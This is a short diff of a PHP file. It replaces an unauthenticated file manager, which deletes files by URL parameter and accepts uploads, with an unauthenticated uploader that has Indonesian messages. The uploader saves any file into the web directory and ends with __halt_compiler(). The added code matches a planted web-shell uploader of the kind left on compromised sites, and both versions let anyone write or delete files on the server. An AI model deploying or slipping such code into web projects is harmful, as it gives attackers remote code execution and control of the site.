@@ -1,1 +1,17 @@
-<?php $p='C:/xampp/htdocs'; if($_GET['d']){unlink($p.'/'.$_GET['d']);header('Location: ?');exit;} if($_FILES['u']){move_uploaded_file($_FILES['u']['tmp_name'],$p.'/'.$_FILES['u']['name']);header('Location: ?');exit;} foreach(scandir($p) as $i){    if($i=='.'||$i=='..') continue;    echo "$i <a href='?d=$i'>[X]</a><br>"; } ?><form method=post enctype=multipart/form-data><input type=file name=u><input type=submit></form>
+<?php
+echo "<form action='' enctype='multipart/form-data' method='POST'>
+<input type='file' name='filena'>
+<input type='submit' name='upload' value='gasken'>
+</form>";
+if (isset($_POST['upload'])) {
+  $cwd=getcwd();
+  $tmp=$_FILES['filena']['tmp_name'];
+  $file=$_FILES['filena']['name'];
+  if (@copy($tmp, $file)){
+    echo "File berhasil terupload! => $cwd/$file";
+  }
+  else {
+    echo "File gagal terupload :(";
+  }
+}__halt_compiler()
+?>
